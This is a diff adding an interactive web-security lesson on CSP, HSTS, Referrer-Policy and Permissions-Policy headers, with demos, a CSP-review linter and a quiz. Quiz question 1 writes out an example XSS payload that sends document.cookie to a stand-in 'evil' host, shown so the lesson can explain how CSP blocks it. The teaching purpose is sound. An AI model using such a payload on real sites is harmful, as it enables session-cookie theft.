@@ -1,0 +1,417 @@
+<!doctype html>
+<html lang="en">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width,initial-scale=1">
+<title>Lesson 11 — Security policy headers: CSP, HSTS, Referrer-Policy, Permissions-Policy</title>
+<link rel="stylesheet" href="../assets/style.css">
+<style>
+  /* Only visuals unique to this lesson. Shared components live in style.css. */
+  .policy {
+    width: 100%;
+    box-sizing: border-box;
+    font-family: var(--mono);
+    font-size: 0.78rem;
+    padding: 0.5rem 0.6rem;
+    border: 1px solid var(--rule);
+    border-radius: 4px;
+    background: var(--code-bg);
+    color: var(--ink);
+    min-height: 4.5rem;
+    resize: vertical;
+  }
+  .findings { list-style: none; padding: 0; margin: 0.6rem 0 0; font-family: var(--sans); font-size: 0.86rem; }
+  .findings li {
+    padding: 0.45rem 0.6rem;
+    border-left: 3px solid var(--rule);
+    background: var(--code-bg);
+    border-radius: 0 4px 4px 0;
+    margin-bottom: 0.35rem;
+  }
+  .findings li.ok { border-left-color: var(--success); }
+  .findings li.warn { border-left-color: var(--accent); }
+  .knobs {
+    font-family: var(--sans);
+    font-size: 0.85rem;
+    display: flex; flex-wrap: wrap; gap: 0.8rem; align-items: center;
+    margin: 0.5rem 0;
+  }
+  .knobs label { display: inline-flex; gap: 0.35rem; align-items: center; }
+  .knobs select, .knobs input[type="text"] {
+    font-family: var(--mono);
+    font-size: 0.78rem;
+    padding: 0.3rem 0.45rem;
+    border: 1px solid var(--rule);
+    border-radius: 4px;
+    background: var(--code-bg);
+    color: var(--ink);
+  }
+</style>
+</head>
+<body>
+
+<div class="meta">
+  <span>Lesson 11</span>
+  <span>Headers track, 4 of 5</span>
+  <span>~12 min</span>
+</div>
+
+<div class="eyebrow">Assume the injection already happened</div>
+<h1>Security policy headers</h1>
+
+<p>Lessons 09 and 10 covered the boundaries <em>between</em> origins. This one is about limiting the damage inside your own — what your page is permitted to load, connect to, run, leak, and use, even when an attacker has managed to get content into it.</p>
+
+<p>That framing matters. Every header here is defence in depth. None of them fixes a vulnerability; each one removes a capability the attacker needs after they've found one.</p>
+
+<h2>Content-Security-Policy</h2>
+
+<p>CSP is an allowlist, evaluated by the browser, of where each kind of resource may come from and whether inline code may run. A representative policy:</p>
+
+<pre><code>Content-Security-Policy:
+  default-src 'self';
+  script-src 'nonce-r4nd0m' 'strict-dynamic';
+  object-src 'none';
+  base-uri 'none';
+  frame-ancestors 'none';
+  connect-src 'self' https://api.example.com;
+  report-to csp-endpoint</code></pre>
+
+<p><code>default-src</code> is the fallback for any fetch directive you didn't specify; the rest narrow individual types. Three of those lines are doing security work that isn't obvious:</p>
+
+<ul>
+  <li><code>object-src 'none'</code> kills <code>&lt;object&gt;</code>, <code>&lt;embed&gt;</code>, and the plugin-era script-execution paths that bypass <code>script-src</code>.</li>
+  <li><code>base-uri 'none'</code> blocks an injected <code>&lt;base href&gt;</code>, which would otherwise silently re-point every relative script URL on the page at the attacker's host. Almost nobody sets this, and it's a complete CSP bypass.</li>
+  <li><code>frame-ancestors 'none'</code> is the modern anti-clickjacking control, superseding <code>X-Frame-Options</code>. Note the direction: <code>frame-src</code> governs what you may embed, <code>frame-ancestors</code> governs who may embed you.</li>
+</ul>
+
+<h3>Why <code>'unsafe-inline'</code> is the whole ballgame</h3>
+
+<p>The dominant XSS payload is an inline <code>&lt;script&gt;</code> or an inline event handler injected into your markup. <code>'unsafe-inline'</code> in <code>script-src</code> permits exactly that. A policy containing it may still restrict which hosts you can load files from, but it has given up on the attack it exists to stop.</p>
+
+<p>Host allowlists don't rescue you either. Google's analysis of CSPs in the wild found the large majority trivially bypassable, mostly because the allowlisted CDNs host JSONP endpoints or old library versions that can be coaxed into executing attacker-supplied strings. Allowlisting a domain means trusting <em>everything</em> on it.</p>
+
+<p>The modern answer is to stop identifying scripts by where they came from and start identifying them by whether the server put them there. A <strong>nonce</strong> is a random value generated per response, placed in the header and on each legitimate <code>&lt;script&gt;</code> tag. Injected markup can't guess it. <strong><code>'strict-dynamic'</code></strong> then says: any script that a trusted script creates at runtime is also trusted — which is how bundlers and loaders keep working without you allowlisting their CDNs.</p>
+
+<pre><code>Content-Security-Policy:
+  script-src 'nonce-r4nd0m' 'strict-dynamic' https: 'unsafe-inline';
+  object-src 'none'; base-uri 'none';</code></pre>
+
+<p>That trailing <code>https: 'unsafe-inline'</code> looks like it undoes everything, and it doesn't: browsers that understand nonces <em>ignore</em> <code>'unsafe-inline'</code>, and browsers that understand <code>'strict-dynamic'</code> ignore host expressions like <code>https:</code>. They're graceful degradation for old engines. This is the shape Google recommends, and it's worth being able to explain in a review, because it always draws a question.</p>
+
+<p>Two operational requirements come with nonces: the value must be <strong>freshly random per response</strong> (a hardcoded nonce is just <code>'unsafe-inline'</code> with extra steps), and the HTML carrying it therefore can't be cached as a static file — which loops straight back to lesson 08's <code>Cache-Control: no-cache</code> on HTML.</p>
+
+<div class="demo">
+  <h4>Demo — a nonce, actually enforced</h4>
+  <p class="hint" style="margin-top:0">This builds a real sandboxed document with a real CSP (via <code>&lt;meta http-equiv&gt;</code>) containing two inline scripts: one carries the nonce, one doesn't. Both try to run; the frame reports what actually happened.</p>
+  <button id="cspNonce" class="responsive">Run with script-src 'nonce-…'</button>
+  <button id="cspOpen" class="danger">Run with 'unsafe-inline' instead</button>
+  <div class="log" id="cspLog">Ready.</div>
+  <div id="cspFrames" style="display:none"></div>
+  <div class="hint">Open the console while you click — the browser logs a "Refused to execute inline script" violation for the blocked one. That refusal is the entire value proposition.</div>
+</div>
+
+<div class="demo">
+  <h4>Demo — policy review</h4>
+  <p class="hint" style="margin-top:0">Paste a <code>Content-Security-Policy</code> value and get the review notes you'd write on the pull request.</p>
+  <textarea class="policy" id="policyInput">default-src 'self'; script-src 'self' 'unsafe-inline' https://cdn.example.com; img-src *</textarea>
+  <button id="lintBtn">Review it</button>
+  <button id="lintStrict">Load a strict example</button>
+  <ul class="findings" id="findings"></ul>
+</div>
+
+<h3>Rolling it out without breaking the site</h3>
+
+<p>Ship <code>Content-Security-Policy-Report-Only</code> first. It enforces nothing and sends a JSON report to your <code>report-to</code> endpoint for every violation that <em>would</em> have occurred. Run it for a couple of weeks, work the reports down to zero, then switch the header name. Going straight to enforcement on a site with any third-party content reliably breaks something in production.</p>
+
+<p>And if you want the tier above CSP: <code>require-trusted-types-for 'script'</code> makes the DOM's dangerous sinks — <code>innerHTML</code>, <code>eval</code>, script <code>src</code> — reject plain strings, so DOM-based XSS becomes a type error at the assignment rather than a bug you hope review catches.</p>
+
+<h2>Strict-Transport-Security</h2>
+
+<pre><code>Strict-Transport-Security: max-age=31536000; includeSubDomains; preload</code></pre>
+
+<p>The problem HSTS solves is the very first request. A user types <code>example.com</code>, the browser tries <code>http://</code>, and an attacker on the network answers before your redirect to HTTPS ever arrives. Redirects can't protect a request that was already intercepted.</p>
+
+<p>HSTS tells the browser to internally rewrite every future <code>http://</code> URL for this host to <code>https://</code> before a packet leaves — for <code>max-age</code> seconds. But note the bootstrap problem: you only learn this <em>after</em> one successful HTTPS visit. That's trust-on-first-use, and it's what the <code>preload</code> token addresses — submit your domain to the HSTS preload list and the rule ships inside the browser binary, so even the very first visit is protected.</p>
+
+<div class="callout">
+  <span class="label">The one-way door</span>
+  <code>includeSubDomains</code> applies to every subdomain, including ones you forgot: internal tools, a legacy staging box, a vendor's <code>status.</code> host on plain HTTP. Those become unreachable, and you cannot fix it by removing the header, because clients already cached the rule for a year. Preload removal takes months to propagate through browser releases. Ramp <code>max-age</code> up gradually (300 → 86400 → a year) and only then consider preload.
+</div>
+
+<h2>Referrer-Policy</h2>
+
+<p>By default the browser attaches a <code>Referer</code> header (misspelled in 1996, permanent ever since) naming the page you came from. On a URL like <code>/reset-password?token=abc123</code>, every third-party script, image, and font on that page learns the token. This is a real and recurring leak class.</p>
+
+<p>Modern browsers default to <code>strict-origin-when-cross-origin</code>: full URL for same-origin navigations, bare origin for cross-origin ones, nothing at all when downgrading HTTPS to HTTP. That's a sane default, but the default is per-browser and a policy makes it explicit.</p>
+
+<div class="demo">
+  <h4>Demo — what leaks, under which policy</h4>
+  <div class="knobs">
+    <label>From <input type="text" id="refFrom" value="https://app.example.com/reset?token=abc123" size="40"></label>
+  </div>
+  <div class="knobs">
+    <label>To <input type="text" id="refTo" value="https://analytics.thirdparty.com/px"></label>
+    <label>Policy
+      <select id="refPolicy">
+        <option>no-referrer</option>
+        <option>origin</option>
+        <option>same-origin</option>
+        <option>strict-origin</option>
+        <option selected>strict-origin-when-cross-origin</option>
+        <option>no-referrer-when-downgrade</option>
+        <option>unsafe-url</option>
+      </select>
+    </label>
+  </div>
+  <div class="log" id="refLog">Pick a combination.</div>
+  <div class="hint">Try <code>unsafe-url</code> with the default URLs, then read the token in the <code>Referer</code> line. Then consider that the real fix is to keep secrets out of URLs in the first place — the header is a mitigation, not a cure.</div>
+</div>
+
+<h2>Permissions-Policy</h2>
+
+<p>Formerly Feature-Policy. It controls which powerful features are available to your document and, crucially, to the iframes you embed:</p>
+
+<pre><code>Permissions-Policy: geolocation=(), camera=(), microphone=(),
+                    payment=(self), fullscreen=(self "https://player.example.com")</code></pre>
+
+<p><code>()</code> is the empty allowlist — nobody, including you. <code>(self)</code> is your own origin only. Adding an origin in quotes delegates to a specific embed. An iframe can be granted a feature with the <code>allow</code> attribute, but only within what the parent document itself was granted; permission flows downward and can only narrow.</p>
+
+<p>Two reasons this belongs in your vocabulary beyond security. It's an audit surface: declaring <code>camera=()</code> on a page with no camera feature means a compromised third-party script can't prompt your users for one. And it's increasingly a <em>performance</em> lever — related policies can enforce things like sized media or lazy-loading defaults on embedded content you don't control.</p>
+
+<h2>The set, at a glance</h2>
+
+<table class="compact">
+  <thead><tr><th>Header</th><th>Attack or leak it removes</th><th>The gotcha</th></tr></thead>
+  <tbody>
+    <tr><td><code>Content-Security-Policy</code></td><td>XSS execution, data exfiltration via <code>connect-src</code></td><td><code>'unsafe-inline'</code> or a JSONP-hosting allowlisted CDN voids it</td></tr>
+    <tr><td><code>Strict-Transport-Security</code></td><td>The interceptable first <code>http://</code> request</td><td><code>includeSubDomains</code> is effectively irreversible for <code>max-age</code></td></tr>
+    <tr><td><code>Referrer-Policy</code></td><td>URL paths and query strings leaking to third parties</td><td>Doesn't help if the secret shouldn't be in the URL at all</td></tr>
+    <tr><td><code>Permissions-Policy</code></td><td>Third-party frames and scripts reaching powerful APIs</td><td>Silent failures — features just don't work, with thin error messages</td></tr>
+    <tr><td><code>X-Content-Type-Options</code></td><td>MIME sniffing turning an upload into script (lesson 08)</td><td>Requires your <code>Content-Type</code> values to actually be right</td></tr>
+    <tr><td><code>X-Frame-Options</code></td><td>Clickjacking (legacy)</td><td>Superseded by <code>frame-ancestors</code>; keep both only for old clients</td></tr>
+  </tbody>
+</table>
+
+<h2>Check your recall</h2>
+
+<div class="quiz">
+  <div class="q-eyebrow">Question 1 of 4</div>
+  <p class="q-prompt">A policy reads <code>script-src 'self' 'unsafe-inline' https://cdn.example.com</code>. An attacker injects <code>&lt;script&gt;fetch('//evil/'+document.cookie)&lt;/script&gt;</code>. What stops them, and what would you change?</p>
+  <input type="text" placeholder="Your answer…" autocomplete="off">
+  <button class="reveal-btn">Reveal answer</button>
+  <div class="answer"><strong>Answer:</strong> Nothing stops them — <code>'unsafe-inline'</code> explicitly permits injected inline scripts, which is the exact payload CSP exists to block. Replace it with a per-response <code>'nonce-…'</code> plus <code>'strict-dynamic'</code>, and add <code>object-src 'none'</code> and <code>base-uri 'none'</code>. Adding <code>connect-src 'self'</code> would also have blocked the exfiltration leg independently.</div>
+</div>
+
+<div class="quiz">
+  <div class="q-eyebrow">Question 2 of 4</div>
+  <p class="q-prompt">Why does a nonce-based CSP force you to reconsider your HTML caching, and what's the interaction with lesson 08?</p>
+  <input type="text" placeholder="Your answer…" autocomplete="off">
+  <button class="reveal-btn">Reveal answer</button>
+  <div class="answer"><strong>Answer:</strong> The nonce must be unguessable and unique per response, so the header and the HTML body must be generated together. A statically cached HTML file would serve the same nonce to everyone, which is equivalent to <code>'unsafe-inline'</code>. So nonce-based CSP requires HTML that is generated per request or at least revalidated (<code>no-cache</code>) — exactly the two-tier caching strategy from lesson 08, now with a second reason behind it.</div>
+</div>
+
+<div class="quiz">
+  <div class="q-eyebrow">Question 3 of 4</div>
+  <p class="q-prompt">Your company ships <code>Strict-Transport-Security: max-age=63072000; includeSubDomains; preload</code>. Two weeks later an internal HTTP-only tool at <code>tools.corp.example.com</code> is unreachable. Why can't you just remove the header?</p>
+  <input type="text" placeholder="Your answer…" autocomplete="off">
+  <button class="reveal-btn">Reveal answer</button>
+  <div class="answer"><strong>Answer:</strong> Every browser that saw the header cached the rule for two years and now rewrites <code>http://tools.corp…</code> to <code>https://</code> before sending anything. Removing the header only affects clients that make a fresh HTTPS request to a host that still serves them; it can't reach clients that will never speak HTTP to you again. With <code>preload</code>, the rule is also compiled into shipped browser binaries and removal takes months. The fix is to give the tool a certificate. The lesson is to ramp <code>max-age</code> and audit subdomains before adding <code>includeSubDomains</code>.</div>
+</div>
+
+<div class="quiz">
+  <div class="q-eyebrow">Question 4 of 4</div>
+  <p class="q-prompt">What's the difference between <code>frame-src</code> and <code>frame-ancestors</code>, and which one replaces <code>X-Frame-Options</code>?</p>
+  <input type="text" placeholder="Your answer…" autocomplete="off">
+  <button class="reveal-btn">Reveal answer</button>
+  <div class="answer"><strong>Answer:</strong> <code>frame-src</code> restricts what your page is allowed to embed; <code>frame-ancestors</code> restricts who is allowed to embed <em>your page</em>. The latter is the anti-clickjacking control and supersedes <code>X-Frame-Options</code>, with the advantage of accepting a list of origins rather than the old header's all-or-one. Note <code>frame-ancestors</code> is ignored in a <code>&lt;meta&gt;</code> CSP — it must be a real header.</div>
+</div>
+
+<div class="lesson-footer">
+  <div class="primary-source">
+    <strong>Primary source for this lesson:</strong>
+    <a href="https://developer.mozilla.org/en-US/docs/Web/HTTP/CSP">MDN — Content Security Policy</a>,
+    <a href="https://web.dev/articles/strict-csp">web.dev — Mitigate XSS with a strict CSP</a>,
+    <a href="https://developer.mozilla.org/en-US/docs/Web/HTTP/Headers/Strict-Transport-Security">MDN — Strict-Transport-Security</a>,
+    <a href="https://developer.mozilla.org/en-US/docs/Web/HTTP/Headers/Referrer-Policy">MDN — Referrer-Policy</a>,
+    and <a href="https://developer.mozilla.org/en-US/docs/Web/HTTP/Headers/Permissions-Policy">MDN — Permissions-Policy</a>.
+  </div>
+  <div>
+    <strong>Next up:</strong> Lesson 12 — <em>Headers that shape performance</em>. <code>Timing-Allow-Origin</code>, <code>Server-Timing</code>, <code>103 Early Hints</code>, priority hints, and client hints — closing the track by tying it back to lesson 07's measurements.
+  </div>
+  <div class="ask-teacher">
+    Stuck on any of this? Ask me directly — I'm your teacher for this workspace. Even "why does this matter" counts.
+  </div>
+</div>
+
+<script>
+  // --- Demo 1: a real, enforced CSP inside a sandboxed frame ---
+  {
+    const log = (m) => {
+      const el = document.getElementById('cspLog');
+      el.textContent += '\n' + m; el.scrollTop = el.scrollHeight;
+    };
+    const host = document.getElementById('cspFrames');
+
+    const run = (policy, label) => {
+      const nonce = 'r4nd0m';
+      // Two inline scripts. The first has no nonce and tries to set a flag;
+      // the second carries the nonce and reports whether the first got through.
+      const doc = `<!doctype html><html><head>
+        <meta http-equiv="Content-Security-Policy" content="${policy}">
+        </head><body>
+        <script>window.__injected = true;<\/script>
+        <script nonce="${nonce}">
+          parent.postMessage({ csp: true, injectedRan: window.__injected === true }, '*');
+        <\/script>
+        <p>no nonce ran? see parent</p>
+        </body></html>`;
+
+      const f = document.createElement('iframe');
+      f.setAttribute('sandbox', 'allow-scripts');
+      f.srcdoc = doc;
+      host.appendChild(f);
+      setTimeout(() => f.remove(), 3000);
+      log(`▸ ${label}`);
+      log(`  policy: ${policy}`);
+    };
+
+    addEventListener('message', (e) => {
+      if (!e.data || e.data.csp !== true) return;
+      log(e.data.injectedRan
+        ? '  ✗ the un-nonced inline script EXECUTED — this policy does not stop XSS'
+        : '  ✓ the un-nonced inline script was refused; only the nonced one ran');
+    });
+
+    document.getElementById('cspNonce').addEventListener('click', () =>
+      run("script-src 'nonce-r4nd0m'", "nonce-based policy"));
+    document.getElementById('cspOpen').addEventListener('click', () =>
+      run("script-src 'unsafe-inline'", "'unsafe-inline' policy"));
+  }
+
+  // --- Demo 2: CSP review ---
+  {
+    const out = document.getElementById('findings');
+    const input = document.getElementById('policyInput');
+
+    const STRICT = "script-src 'nonce-{RANDOM}' 'strict-dynamic' https: 'unsafe-inline'; object-src 'none'; base-uri 'none'; frame-ancestors 'none'; report-to csp-endpoint";
+
+    const review = () => {
+      const raw = input.value.trim();
+      const directives = {};
+      raw.split(';').map(s => s.trim()).filter(Boolean).forEach(d => {
+        const [name, ...values] = d.split(/\s+/);
+        directives[name.toLowerCase()] = values;
+      });
+
+      const script = directives['script-src'] || directives['default-src'] || [];
+      const has = (v) => script.some(s => s === v);
+      const hasNonce = script.some(s => s.startsWith("'nonce-"));
+      const hasHash = script.some(s => s.startsWith("'sha256-") || s.startsWith("'sha384-") || s.startsWith("'sha512-"));
+      const hostExprs = script.filter(s => !s.startsWith("'"));
+
+      const notes = [];
+      const add = (cls, text) => notes.push({ cls, text });
+
+      if (!directives['script-src'] && !directives['default-src']) {
+        add('warn', 'No script-src and no default-src — scripts are unrestricted. This policy does nothing about XSS.');
+      }
+      if (has("'unsafe-inline'") && !hasNonce && !hasHash) {
+        add('warn', "'unsafe-inline' with no nonce or hash: injected inline scripts execute freely. This is the single most common way a CSP ends up decorative.");
+      }
+      if (has("'unsafe-inline'") && (hasNonce || hasHash)) {
+        add('ok', "'unsafe-inline' is present but a nonce/hash is too — supporting browsers ignore it, so this is fine as a fallback for old engines.");
+      }
+      if (has("'unsafe-eval'")) {
+        add('warn', "'unsafe-eval' permits eval() and new Function(), re-opening string-to-code. Usually a build-tool artifact worth chasing down.");
+      }
+      if (hasNonce) add('ok', 'Nonce-based — make sure it is freshly random per response, and that the HTML is not statically cached.');
+      if (has("'strict-dynamic'")) add('ok', "'strict-dynamic' present: trust propagates to dynamically inserted scripts, so host allowlists become unnecessary.");
+      if (hostExprs.length && !has("'strict-dynamic'")) {
+        add('warn', `Host allowlist (${hostExprs.join(', ')}) without 'strict-dynamic'. Allowlisting a CDN trusts everything on it, including JSONP endpoints and old libraries that can be turned into script gadgets.`);
+      }
+      if (script.includes('*')) add('warn', "A bare '*' in script-src allows any host. Equivalent to no policy for practical purposes.");
+      if (!directives['object-src'] && !(directives['default-src'] || []).includes("'none'")) {
+        add('warn', "No object-src 'none' — <object> and <embed> remain a script-execution path around script-src.");
+      }
+      if (!directives['base-uri']) {
+        add('warn', "No base-uri — an injected <base href> can re-point every relative script URL at an attacker host. Cheap and important: base-uri 'none'.");
+      }
+      if (!directives['frame-ancestors']) {
+        add('warn', 'No frame-ancestors — nothing here prevents clickjacking. (Only works as a real header, not in a <meta> tag.)');
+      }
+      if (!directives['report-to'] && !directives['report-uri']) {
+        add('warn', 'No reporting endpoint. You will not find out what this policy breaks, or what it blocks in the wild.');
+      }
+      if (!notes.length) add('ok', 'Nothing flagged.');
+
+      out.innerHTML = '';
+      notes.forEach(n => {
+        const li = document.createElement('li');
+        li.className = n.cls;
+        li.textContent = (n.cls === 'ok' ? '✓ ' : '⚠ ') + n.text;
+        out.appendChild(li);
+      });
+    };
+
+    document.getElementById('lintBtn').addEventListener('click', review);
+    document.getElementById('lintStrict').addEventListener('click', () => {
+      input.value = STRICT;
+      review();
+    });
+    review();
+  }
+
+  // --- Demo 3: Referrer-Policy outcomes ---
+  {
+    const log = document.getElementById('refLog');
+
+    const compute = () => {
+      let from, to;
+      try {
+        from = new URL(document.getElementById('refFrom').value);
+        to = new URL(document.getElementById('refTo').value);
+      } catch {
+        log.textContent = 'One of those URLs does not parse.';
+        return;
+      }
+      const policy = document.getElementById('refPolicy').value;
+      const sameOrigin = from.origin === to.origin;
+      const downgrade = from.protocol === 'https:' && to.protocol === 'http:';
+      const full = from.href;
+      const originOnly = from.origin + '/';
+
+      let sent;
+      switch (policy) {
+        case 'no-referrer': sent = null; break;
+        case 'origin': sent = originOnly; break;
+        case 'same-origin': sent = sameOrigin ? full : null; break;
+        case 'strict-origin': sent = downgrade ? null : originOnly; break;
+        case 'strict-origin-when-cross-origin':
+          sent = downgrade ? null : (sameOrigin ? full : originOnly); break;
+        case 'no-referrer-when-downgrade': sent = downgrade ? null : full; break;
+        case 'unsafe-url': sent = full; break;
+      }
+
+      const leaksPath = sent !== null && sent === full && !sameOrigin;
+      log.textContent = [
+        `Referrer-Policy: ${policy}`,
+        `${sameOrigin ? 'same-origin' : 'cross-origin'} request${downgrade ? ', HTTPS → HTTP downgrade' : ''}`,
+        '',
+        sent === null ? 'Referer: (not sent)' : `Referer: ${sent}`,
+        '',
+        leaksPath
+          ? '⚠ the full path and query — including anything secret in it — is handed to a third party'
+          : (sent === null ? '✓ nothing leaks' : '✓ only the origin leaks; path and query are withheld')
+      ].join('\n');
+    };
+
+    ['refFrom', 'refTo', 'refPolicy'].forEach(id =>
+      document.getElementById(id).addEventListener('input', compute));
+    document.getElementById('refPolicy').addEventListener('change', compute);
+    compute();
+  }
+</script>
+
+<script src="../assets/quiz.js"></script>
+</body>
+</html>
